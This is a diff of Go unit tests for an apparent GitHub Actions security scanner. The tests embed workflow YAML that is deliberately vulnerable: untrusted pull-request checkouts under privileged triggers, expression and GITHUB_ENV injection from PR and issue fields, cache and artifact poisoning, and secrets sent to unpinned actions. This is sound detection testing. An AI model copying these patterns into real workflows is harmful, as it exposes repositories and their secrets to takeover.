@@ -1,341 +1,679 @@
 package rules_test
 
 import (
-	"os"
-	"path/filepath"
-	"sort"
+	"context"
 	"strings"
 	"testing"
 
+	"github.com/nshekhawat/wfguard/internal/advisory"
 	"github.com/nshekhawat/wfguard/internal/findings"
-	"github.com/nshekhawat/wfguard/internal/ingest"
 	"github.com/nshekhawat/wfguard/internal/rules"
 	"github.com/nshekhawat/wfguard/internal/workflow"
 )
 
-// Each case asserts that the rule pass against the given testdata file
-// produces *at least* the expected unique kinds, and produces *none* of the
-// listed unexpected kinds. We don't pin counts because rule rewording can
-// merge findings; we do pin the expected highest severity per kind.
-type ruleCase struct {
-	name             string
-	fixture          string
-	expectKinds      map[string]findings.Severity
-	mustNotEmitKinds []string
+// repo builds a Repo from path -> YAML. Paths ending in action.yml are
+// parsed as actions; .github/workflows/actions.lock is recorded as present.
+func repo(t *testing.T, files map[string]string) *workflow.Repo {
+	t.Helper()
+	r := &workflow.Repo{Name: "test", Files: map[string]bool{}}
+	for p, src := range files {
+		if strings.HasSuffix(p, "actions.lock") {
+			r.Files[p] = true
+			continue
+		}
+		kind := workflow.KindWorkflow
+		if strings.HasSuffix(p, "action.yml") {
+			kind = workflow.KindAction
+		}
+		wf, err := workflow.Parse(p, []byte(src), kind)
+		if err != nil {
+			t.Fatalf("parse %s: %v", p, err)
+		}
+		if kind == workflow.KindAction {
+			r.Actions = append(r.Actions, wf)
+		} else {
+			r.Workflows = append(r.Workflows, wf)
+		}
+	}
+	return r
 }
 
-func TestRules_OnTestdata(t *testing.T) {
-	cases := []ruleCase{
-		{
-			name:    "pwn_request",
-			fixture: "pwn_request.yml",
-			expectKinds: map[string]findings.Severity{
-				"pwn-request":       findings.Critical,
-				"broad-permissions": findings.Low,
-			},
-			// pwn_request.yml uses actions/checkout@v4 and actions/setup-node@v4
-			// — both trusted publishers — so UnpinnedRule must NOT fire on them.
-			mustNotEmitKinds: []string{"unpinned-action"},
-		},
-		{
-			name:    "expression_injection",
-			fixture: "expression_injection.yml",
-			expectKinds: map[string]findings.Severity{
-				"expression-injection": findings.Critical, // direct case
-			},
-		},
-		{
-			name:    "secrets_leak",
-			fixture: "secrets_leak.yml",
-			expectKinds: map[string]findings.Severity{
-				"secrets-exposure": findings.High,
-				"unpinned-action":  findings.Medium,
-			},
-		},
-		{
-			name:    "unpinned",
-			fixture: "unpinned.yml",
-			expectKinds: map[string]findings.Severity{
-				"unpinned-action": findings.Medium,
-			},
-			// This file is pinned-permissions and uses no compromised actions:
-			mustNotEmitKinds: []string{"pwn-request", "compromised-action", "broad-permissions", "expression-injection"},
-		},
-		{
-			name:    "broad_permissions",
-			fixture: "broad_permissions.yml",
-			expectKinds: map[string]findings.Severity{
-				"broad-permissions": findings.Medium, // explicit write-all
-			},
-		},
-		{
-			name:    "known_bad",
-			fixture: "known_bad.yml",
-			expectKinds: map[string]findings.Severity{
-				"compromised-action": findings.High,
-				"unpinned-action":    findings.Medium,
-			},
-		},
-		{
-			name:    "self_hosted_pr",
-			fixture: "self_hosted_pr.yml",
-			expectKinds: map[string]findings.Severity{
-				"self-hosted-runner-pr": findings.High,
-			},
-		},
-		{
-			name:    "reusable_workflow",
-			fixture: "reusable_workflow.yml",
-			expectKinds: map[string]findings.Severity{
-				"reusable-workflow-input-injection": findings.Medium,
-			},
-		},
+func run(t *testing.T, id string, files map[string]string, online rules.Online) []findings.Finding {
+	t.Helper()
+	r := rules.ByID(id)
+	if r == nil {
+		t.Fatalf("no rule %s", id)
 	}
+	c := &rules.Context{Ctx: context.Background(), Repo: repo(t, files), Compromised: advisory.Builtin(), Online: online}
+	return r.Check(c)
+}
 
-	for _, tc := range cases {
-		t.Run(tc.name, func(t *testing.T) {
-			wf := loadFixture(t, "vulnerable", tc.fixture)
-			fs := rules.Run(rules.Default(), wf)
+const wf = ".github/workflows/w.yml"
 
-			byKind := map[string]findings.Severity{}
-			for _, f := range fs {
-				if cur, ok := byKind[f.Kind]; !ok || f.Severity.Order() > cur.Order() {
-					byKind[f.Kind] = f.Severity
+type tc struct {
+	name  string
+	files map[string]string
+	want  int
+	sev   findings.Severity // severity of the first finding, if want > 0
+	line  int               // line of the first finding, if non-zero
+	msg   string            // substring expected in the first message
+}
+
+func check(t *testing.T, id string, cases []tc) {
+	t.Helper()
+	for _, c := range cases {
+		t.Run(id+"/"+c.name, func(t *testing.T) {
+			got := run(t, id, c.files, nil)
+			if len(got) != c.want {
+				for _, g := range got {
+					t.Logf("  %s:%d %s %s", g.File, g.Line, g.Severity, g.Message)
 				}
+				t.Fatalf("got %d findings, want %d", len(got), c.want)
 			}
-
-			for kind, wantSev := range tc.expectKinds {
-				gotSev, ok := byKind[kind]
-				if !ok {
-					t.Errorf("missing finding kind %q (got: %v)", kind, kindList(byKind))
-					continue
-				}
-				if gotSev.Order() < wantSev.Order() {
-					t.Errorf("kind %q: severity %s, want at least %s", kind, gotSev, wantSev)
-				}
+			if c.want == 0 {
+				return
 			}
-			for _, kind := range tc.mustNotEmitKinds {
-				if _, ok := byKind[kind]; ok {
-					t.Errorf("unexpected finding kind %q in safe-from-this-angle fixture", kind)
-				}
+			if c.sev != "" && got[0].Severity != c.sev {
+				t.Errorf("severity = %s, want %s (%s)", got[0].Severity, c.sev, got[0].Message)
+			}
+			if c.line != 0 && got[0].Line != c.line {
+				t.Errorf("line = %d, want %d", got[0].Line, c.line)
+			}
+			if c.msg != "" && !strings.Contains(got[0].Message, c.msg) {
+				t.Errorf("message %q does not contain %q", got[0].Message, c.msg)
+			}
+			if got[0].RuleID != id {
+				t.Errorf("rule id = %s", got[0].RuleID)
 			}
 		})
 	}
 }
 
-func TestRules_SafeFixtureProducesNoFindings(t *testing.T) {
-	wf := loadFixture(t, "safe", "safe.yml")
-	fs := rules.Run(rules.Default(), wf)
-	if len(fs) != 0 {
-		var summary []string
-		for _, f := range fs {
-			summary = append(summary, string(f.Severity)+":"+f.Kind+"@"+f.Location)
+func TestAllRulesHaveCompleteMetadata(t *testing.T) {
+	seen := map[string]bool{}
+	for _, r := range rules.All() {
+		m := r.Meta()
+		if m.ID == "" || m.Title == "" || m.Summary == "" || m.Description == "" || m.Remediation == "" || m.Category == "" {
+			t.Errorf("%s: incomplete metadata", m.ID)
 		}
-		t.Fatalf("safe.yml produced %d findings: %v", len(fs), summary)
+		if m.Severity.Order() == 0 || m.Confidence.Order() == 0 {
+			t.Errorf("%s: missing default severity/confidence", m.ID)
+		}
+		if len(m.CWE) == 0 {
+			t.Errorf("%s: no CWE mapping", m.ID)
+		}
+		if seen[m.ID] {
+			t.Errorf("duplicate rule id %s", m.ID)
+		}
+		seen[m.ID] = true
 	}
 }
 
-func TestUnpinnedRule_IgnoresShaPinned(t *testing.T) {
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "actions/checkout@a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2"},
-				},
-			},
-		},
-	}
-	if got := (rules.UnpinnedRule{}).Check(wf); len(got) != 0 {
-		t.Errorf("UnpinnedRule fired on a SHA-pinned step: %v", got)
-	}
+func TestExpressionInjection(t *testing.T) {
+	check(t, "expression-injection", []tc{
+		{name: "direct in privileged trigger", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          echo hi
+          echo "${{ github.event.pull_request.title }}"
+`}, want: 1, sev: findings.Critical, line: 8, msg: "pull_request.title"},
+		{name: "bracket syntax and case", files: map[string]string{wf: `on: issue_comment
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo ${{ github.event['comment']['BODY'] }}
+`}, want: 1, sev: findings.Critical},
+		{name: "github-script sink", files: map[string]string{wf: `on: issues
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: console.log("${{ github.event.issue.title }}")
+`}, want: 1, sev: findings.Critical},
+		{name: "push trigger is high", files: map[string]string{wf: `on: push
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "${{ github.event.head_commit.message }}"
+`}, want: 1, sev: findings.High},
+		{name: "fork-only pull_request is medium", files: map[string]string{wf: `on: pull_request
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "${{ github.head_ref }}"
+`}, want: 1, sev: findings.Medium},
+		{name: "same-repo gate lowers severity", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    if: github.event.pull_request.head.repo.full_name == github.repository
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "${{ github.event.pull_request.title }}"
+`}, want: 1, sev: findings.High, msg: "Guarded"},
+		{name: "env indirection is safe", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - env:
+          TITLE: ${{ github.event.pull_request.title }}
+        run: echo "$TITLE"
+`}, want: 0},
+		{name: "env indirection re-evaluated by eval", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    env:
+      TITLE: ${{ github.event.pull_request.title }}
+    steps:
+      - run: |
+          eval "echo $TITLE"
+`}, want: 1, sev: findings.High},
+		{name: "trusted contexts ignored", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "${{ github.event.pull_request.number }} ${{ github.sha }} ${{ github.event.pull_request.head.sha }}"
+`}, want: 0},
+		{name: "composite action", files: map[string]string{"act/action.yml": `name: a
+runs:
+  using: composite
+  steps:
+    - shell: bash
+      run: echo "${{ github.event.issue.body }}"
+`}, want: 1, sev: findings.High},
+	})
 }
 
-func TestUnpinnedRule_FlagsTagOnUnverifiedPublisher(t *testing.T) {
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "thirdparty-vendor/some-tool@v1"},
-				},
-			},
-		},
-	}
-	got := (rules.UnpinnedRule{}).Check(wf)
-	if len(got) != 1 {
-		t.Fatalf("UnpinnedRule = %d findings, want 1 (unverified + mutable ref)", len(got))
-	}
-	if got[0].Kind != "unpinned-action" {
-		t.Errorf("Kind = %q", got[0].Kind)
-	}
+func TestGitHubEnvInjection(t *testing.T) {
+	check(t, "github-env-injection", []tc{
+		{name: "direct expression to GITHUB_ENV", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "BRANCH=${{ github.head_ref }}" >> $GITHUB_ENV
+`}, want: 1, sev: findings.Critical},
+		{name: "artifact content in workflow_run", files: map[string]string{wf: `on:
+  workflow_run:
+    workflows: [ci]
+    types: [completed]
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          run-id: ${{ github.event.workflow_run.id }}
+      - run: echo "PR=$(cat pr_number)" >> "$GITHUB_ENV"
+`}, want: 1, sev: findings.Critical, msg: "artifact"},
+		{name: "constant value fine", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "FOO=bar" >> $GITHUB_ENV
+`}, want: 0},
+	})
 }
 
-func TestUnpinnedRule_SilentOnTrustedPublisherTag(t *testing.T) {
-	// actions/checkout@v4 is mutable but the publisher is on the well-known
-	// allowlist with no incident history — flagging is more noise than
-	// signal, per the project's "actionable risk only" stance.
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "actions/checkout@v4"},
-				},
-			},
-		},
-	}
-	if got := (rules.UnpinnedRule{}).Check(wf); len(got) != 0 {
-		t.Errorf("UnpinnedRule fired on trusted publisher @v4: %v", got)
-	}
+func TestInputInjectionCallGraph(t *testing.T) {
+	callee := `on:
+  workflow_call:
+    inputs:
+      title: {type: string}
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo "${{ inputs.title }}"
+`
+	check(t, "input-injection", []tc{
+		{name: "no local callers", files: map[string]string{".github/workflows/callee.yml": callee}, want: 1, sev: findings.Medium},
+		{name: "tainted caller escalates", files: map[string]string{
+			".github/workflows/callee.yml": callee,
+			".github/workflows/caller.yml": `on: pull_request_target
+jobs:
+  c:
+    uses: ./.github/workflows/callee.yml
+    with:
+      title: ${{ github.event.pull_request.title }}
+`}, want: 1, sev: findings.Critical, msg: "caller.yml"},
+		{name: "trusted caller is low", files: map[string]string{
+			".github/workflows/callee.yml": callee,
+			".github/workflows/caller.yml": `on: push
+jobs:
+  c:
+    uses: ./.github/workflows/callee.yml
+    with:
+      title: release
+`}, want: 1, sev: findings.Low},
+		{name: "two-hop through composite action", files: map[string]string{
+			".github/actions/greet/action.yml": `name: greet
+inputs:
+  who: {}
+runs:
+  using: composite
+  steps:
+    - shell: bash
+      run: echo "hello ${{ inputs.who }}"
+`,
+			".github/workflows/callee.yml": `on:
+  workflow_call:
+    inputs:
+      title: {type: string}
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: ./.github/actions/greet
+        with:
+          who: ${{ inputs.title }}
+`,
+			".github/workflows/caller.yml": `on: issues
+jobs:
+  c:
+    uses: ./.github/workflows/callee.yml
+    with:
+      title: ${{ github.event.issue.title }}
+`}, want: 1, sev: findings.Critical, msg: "→"},
+	})
 }
 
-func TestUnpinnedRule_TrustedOrgsSilencesNoise(t *testing.T) {
-	// thirdparty-vendor is NOT on the built-in well-known list, so the rule
-	// normally fires (covered by TestUnpinnedRule_FlagsTagOnUnverifiedPublisher).
-	// With TrustedOrgs adding the same owner, it should fall silent — that's
-	// the whole point of the --trusted-org flag.
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "thirdparty-vendor/some-tool@v1"},
-				},
-			},
-		},
-	}
-	r := rules.UnpinnedRule{TrustedOrgs: []string{"ThirdParty-Vendor"}}
-	if got := r.Check(wf); len(got) != 0 {
-		t.Errorf("UnpinnedRule fired despite trusted-org match (case-insensitive): %v", got)
-	}
+func TestUntrustedCheckout(t *testing.T) {
+	check(t, "untrusted-checkout", []tc{
+		{name: "classic pwn request", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: npm ci && npm test
+`}, want: 1, sev: findings.Critical, line: 8},
+		{name: "gh pr checkout under issue_comment", files: map[string]string{wf: `on: issue_comment
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: gh pr checkout ${{ github.event.issue.number }}
+      - run: make
+`}, want: 1, sev: findings.Critical},
+		{name: "refs/pull merge ref", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: refs/pull/${{ github.event.pull_request.number }}/merge
+      - run: pnpm build
+`}, want: 1, sev: findings.Critical},
+		{name: "checkout without execution is high", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+          persist-credentials: false
+`}, want: 1, sev: findings.High},
+		{name: "label gate is TOCTOU", files: map[string]string{wf: `on:
+  pull_request_target:
+    types: [labeled]
+jobs:
+  a:
+    if: contains(github.event.pull_request.labels.*.name, 'safe to test')
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.ref }}
+      - run: make test
+`}, want: 1, sev: findings.High, msg: "TOCTOU"},
+		{name: "unsafe opt-in flagged", files: map[string]string{wf: `on: workflow_run
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+        with:
+          allow-unsafe-pr-checkout: true
+      - run: make
+`}, want: 1},
+		{name: "base checkout is fine", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: make
+`}, want: 0},
+		{name: "pull_request is fine", files: map[string]string{wf: `on: pull_request
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: make
+`}, want: 0},
+	})
 }
 
-func TestUnpinnedRule_TrustedOrgsStillFiresForKnownBad(t *testing.T) {
-	// Even if you trust tj-actions, the rule must still fire because of the
-	// compromised-history short-circuit. Trust isn't a free pass.
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "tj-actions/changed-files@v44"},
-				},
-			},
-		},
-	}
-	r := rules.UnpinnedRule{TrustedOrgs: []string{"tj-actions"}}
-	if got := r.Check(wf); len(got) != 1 {
-		t.Errorf("UnpinnedRule should still fire for known-bad even when org is trusted, got %d", len(got))
-	}
+func TestArtifactPoisoning(t *testing.T) {
+	check(t, "artifact-poisoning", []tc{
+		{name: "download into workspace then run", files: map[string]string{wf: `on: workflow_run
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          run-id: ${{ github.event.workflow_run.id }}
+          github-token: ${{ github.token }}
+      - run: ./deploy.sh
+`}, want: 1, sev: findings.High},
+		{name: "download to temp is medium/low-confidence", files: map[string]string{wf: `on: workflow_run
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          path: ${{ runner.temp }}/artifacts
+      - run: echo done
+`}, want: 1, sev: findings.Medium},
+	})
 }
 
-func TestSecretsExposureRule_TrustedOrgsSilencesNoise(t *testing.T) {
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "thirdparty-vendor/some-tool@v1", With: map[string]any{
-						"token": "${{ secrets.MY_TOKEN }}",
-					}},
-				},
-			},
-		},
-	}
-	// Without trust: rule fires (unpinned + secret).
-	if got := (rules.SecretsExposureRule{}).Check(wf); len(got) != 1 {
-		t.Fatalf("baseline: SecretsExposureRule should fire, got %d", len(got))
-	}
-	// With trust: silent.
-	r := rules.SecretsExposureRule{TrustedOrgs: []string{"thirdparty-vendor"}}
-	if got := r.Check(wf); len(got) != 0 {
-		t.Errorf("SecretsExposureRule fired despite trusted-org match: %v", got)
-	}
+func TestCachePoisoning(t *testing.T) {
+	release := `on:
+  push:
+    tags: ['v*']
+permissions:
+  id-token: write
+jobs:
+  publish:
+    runs-on: ubuntu-latest
+    environment: npm
+    steps:
+      - uses: actions/setup-node@v4
+        with:
+          cache: pnpm
+      - run: pnpm publish
+`
+	check(t, "cache-poisoning", []tc{
+		{name: "release restores cache, untrusted workflow exists", files: map[string]string{
+			".github/workflows/release.yml": release,
+			".github/workflows/bundle.yml":  "on: pull_request_target\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo\n",
+		}, want: 1, sev: findings.High, msg: "bundle.yml"},
+		{name: "no untrusted workflow is low", files: map[string]string{".github/workflows/release.yml": release}, want: 1, sev: findings.Low},
+		{name: "non-release job ignored", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/cache@v4
+        with: {path: x, key: y}
+`}, want: 0},
+	})
 }
 
-func TestUnpinnedRule_FiresForKnownBadEvenIfTrusted(t *testing.T) {
-	// tj-actions is on the known-bad list. Even on a tag, we WANT to flag
-	// it — the public-incident-history short-circuits the well-known gate.
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "tj-actions/changed-files@v44"},
-				},
-			},
-		},
-	}
-	got := (rules.UnpinnedRule{}).Check(wf)
-	if len(got) != 1 {
-		t.Fatalf("UnpinnedRule should fire for known-bad action on a tag, got %d findings", len(got))
-	}
+func TestBotAndUnsoundConditions(t *testing.T) {
+	check(t, "bot-conditions", []tc{
+		{name: "actor dependabot", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    if: github.actor == 'dependabot[bot]'
+    runs-on: ubuntu-latest
+    steps:
+      - run: gh pr merge --auto
+`}, want: 1, sev: findings.High},
+		{name: "pr author is fine", files: map[string]string{wf: `on: pull_request_target
+jobs:
+  a:
+    if: github.event.pull_request.user.login == 'dependabot[bot]'
+    runs-on: ubuntu-latest
+    steps:
+      - run: gh pr merge --auto
+`}, want: 0},
+	})
+	check(t, "unsound-condition", []tc{
+		{name: "two expressions", files: map[string]string{wf: `on: push
+jobs:
+  a:
+    if: ${{ github.ref == 'refs/heads/main' }} && ${{ github.actor == 'me' }}
+    runs-on: ubuntu-latest
+    steps: [{run: echo}]
+`}, want: 1},
+		{name: "block scalar", files: map[string]string{wf: `on: push
+jobs:
+  a:
+    if: |
+      ${{ github.ref == 'refs/heads/main' }}
+    runs-on: ubuntu-latest
+    steps: [{run: echo}]
+`}, want: 1},
+		{name: "single expression ok", files: map[string]string{wf: `on: push
+jobs:
+  a:
+    if: ${{ github.ref == 'refs/heads/main' && github.actor == 'me' }}
+    runs-on: ubuntu-latest
+    steps: [{run: echo}]
+`}, want: 0},
+	})
 }
 
-func TestKnownBadRule_OnlyFiresWhenInList(t *testing.T) {
-	wf := &workflow.Workflow{
-		Path: "x.yml",
-		Jobs: map[string]*workflow.Job{
-			"j": {
-				ID: "j",
-				Steps: []*workflow.Step{
-					{Index: 0, Uses: "tj-actions/changed-files@v44"},
-					{Index: 1, Uses: "actions/checkout@v4"},
-				},
-			},
-		},
-	}
-	got := rules.KnownBadActionRule{KnownBad: rules.DefaultKnownBad()}.Check(wf)
-	if len(got) != 1 {
-		t.Fatalf("KnownBadActionRule = %d findings, want 1", len(got))
-	}
-	if !strings.Contains(got[0].Evidence, "tj-actions/changed-files") {
-		t.Errorf("evidence missing the offending uses string: %q", got[0].Evidence)
-	}
+func TestPermissionsAndSecrets(t *testing.T) {
+	check(t, "excessive-permissions", []tc{
+		{name: "write-all on privileged", files: map[string]string{wf: "on: issue_comment\npermissions: write-all\njobs:\n  a:\n    runs-on: x\n    steps: [{run: echo}]\n"}, want: 1, sev: findings.High},
+		{name: "missing on privileged", files: map[string]string{wf: "on: pull_request_target\njobs:\n  a:\n    runs-on: x\n    steps: [{run: echo}]\n"}, want: 1, sev: findings.Medium},
+		{name: "missing on push is low", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps: [{run: echo}]\n"}, want: 1, sev: findings.Low},
+		{name: "declared is fine", files: map[string]string{wf: "on: push\npermissions: {}\njobs:\n  a:\n    runs-on: x\n    steps: [{run: echo}]\n"}, want: 0},
+	})
+	check(t, "secrets-inherit", []tc{
+		{name: "third party", files: map[string]string{wf: "on: push\njobs:\n  a:\n    uses: other/repo/.github/workflows/x.yml@v1\n    secrets: inherit\n"}, want: 1, sev: findings.High},
+		{name: "local", files: map[string]string{wf: "on: push\njobs:\n  a:\n    uses: ./.github/workflows/x.yml\n    secrets: inherit\n"}, want: 1, sev: findings.Medium},
+	})
+	check(t, "overprovisioned-secrets", []tc{
+		{name: "toJSON", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - env:\n          ALL: ${{ toJSON(secrets) }}\n        run: echo\n"}, want: 1},
+	})
+	check(t, "secrets-exposure", []tc{
+		{name: "secret to tag-pinned 3p", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: rando/deploy@v1\n        with:\n          token: ${{ secrets.DEPLOY }}\n"}, want: 1},
+		{name: "GITHUB_TOKEN only ignored", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: rando/deploy@v1\n        with:\n          token: ${{ secrets.GITHUB_TOKEN }}\n"}, want: 0},
+		{name: "sha pinned ok", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: rando/deploy@0123456789abcdef0123456789abcdef01234567\n        with:\n          token: ${{ secrets.DEPLOY }}\n"}, want: 0},
+	})
 }
 
-// ---------------------------------------------------------------------------
-
-// loadFixture copies a workflow file from /testdata/<bucket>/<name> into a
-// throw-away repo layout and runs the real ingest pipeline against it.
-func loadFixture(t *testing.T, bucket, name string) *workflow.Workflow {
-	t.Helper()
-	repo := t.TempDir()
-	wfDir := filepath.Join(repo, ".github", "workflows")
-	if err := os.MkdirAll(wfDir, 0o755); err != nil {
-		t.Fatal(err)
-	}
-	src := filepath.Join("..", "..", "testdata", bucket, name)
-	b, err := os.ReadFile(src)
-	if err != nil {
-		t.Fatalf("read fixture %s: %v", src, err)
-	}
-	if err := os.WriteFile(filepath.Join(wfDir, name), b, 0o644); err != nil {
-		t.Fatal(err)
-	}
-	wfs, errs := ingest.ScanRepo(repo)
-	for _, e := range errs {
-		t.Errorf("ingest: %v", e)
-	}
-	if len(wfs) != 1 {
-		t.Fatalf("expected 1 workflow from fixture, got %d", len(wfs))
-	}
-	return wfs[0]
+func TestPublishing(t *testing.T) {
+	check(t, "unprotected-publish", []tc{
+		{name: "oidc without environment from dispatch", files: map[string]string{wf: `on: workflow_dispatch
+permissions:
+  id-token: write
+jobs:
+  release:
+    runs-on: ubuntu-latest
+    steps:
+      - run: npm publish --provenance
+`}, want: 1, sev: findings.Critical},
+		{name: "token without environment on tag push", files: map[string]string{wf: `on:
+  push:
+    tags: ['v*']
+jobs:
+  release:
+    runs-on: ubuntu-latest
+    steps:
+      - run: twine upload dist/*
+        env:
+          TWINE_PASSWORD: ${{ secrets.PYPI_API_TOKEN }}
+`}, want: 1, sev: findings.High},
+		{name: "environment present", files: map[string]string{wf: `on: workflow_dispatch
+jobs:
+  release:
+    runs-on: ubuntu-latest
+    environment: pypi
+    permissions:
+      id-token: write
+    steps:
+      - uses: pypa/gh-action-pypi-publish@release/v1
+`}, want: 0},
+	})
+	check(t, "long-lived-publish-token", []tc{
+		{name: "npm token", files: map[string]string{wf: "on: release\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: npm publish\n        env:\n          NODE_AUTH_TOKEN: ${{ secrets.NPM_TOKEN }}\n"}, want: 1},
+		{name: "oidc only", files: map[string]string{wf: "on: release\njobs:\n  a:\n    runs-on: x\n    environment: npm\n    permissions: {id-token: write}\n    steps:\n      - run: npm publish\n"}, want: 0},
+	})
 }
 
-func kindList(m map[string]findings.Severity) []string {
-	keys := make([]string, 0, len(m))
-	for k := range m {
-		keys = append(keys, k)
+func TestArtipackedAndInsecureCommands(t *testing.T) {
+	check(t, "artipacked", []tc{
+		{name: "uploads workspace", files: map[string]string{wf: `on: push
+jobs:
+  a:
+    runs-on: x
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/upload-artifact@v4
+        with:
+          path: .
+`}, want: 1, sev: findings.High},
+		{name: "plain checkout low", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v4\n"}, want: 1, sev: findings.Low},
+		{name: "disabled", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          persist-credentials: false\n"}, want: 0},
+	})
+	check(t, "insecure-commands", []tc{
+		{name: "enabled", files: map[string]string{wf: "on: push\nenv:\n  ACTIONS_ALLOW_UNSECURE_COMMANDS: true\njobs:\n  a:\n    runs-on: x\n    steps: [{run: echo}]\n"}, want: 1, line: 3},
+	})
+}
+
+func TestSupplyChainOffline(t *testing.T) {
+	check(t, "unpinned-action", []tc{
+		{name: "untrusted tag", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: rando/thing@v1\n"}, want: 1, sev: findings.Medium},
+		{name: "trusted tag low", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v4\n"}, want: 1, sev: findings.Low},
+		{name: "untrusted branch high", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: rando/thing@main\n"}, want: 1, sev: findings.High},
+		{name: "reusable workflow", files: map[string]string{wf: "on: push\njobs:\n  a:\n    uses: rando/wf/.github/workflows/x.yml@v2\n"}, want: 1, msg: "lockfile"},
+		{name: "lockfile lowers step severity", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: rando/thing@v1\n", ".github/workflows/actions.lock": ""}, want: 1, sev: findings.Low},
+		{name: "sha and local ok", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: rando/thing@0123456789abcdef0123456789abcdef01234567\n      - uses: ./local\n"}, want: 0},
+	})
+	check(t, "compromised-action", []tc{
+		{name: "known bad commit", files: map[string]string{wf: "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - uses: tj-actions/changed-files@0e58ed8671d6b60d0890c21b07f8835ace038e67\n"}, want: 1, sev: findings.Critical},
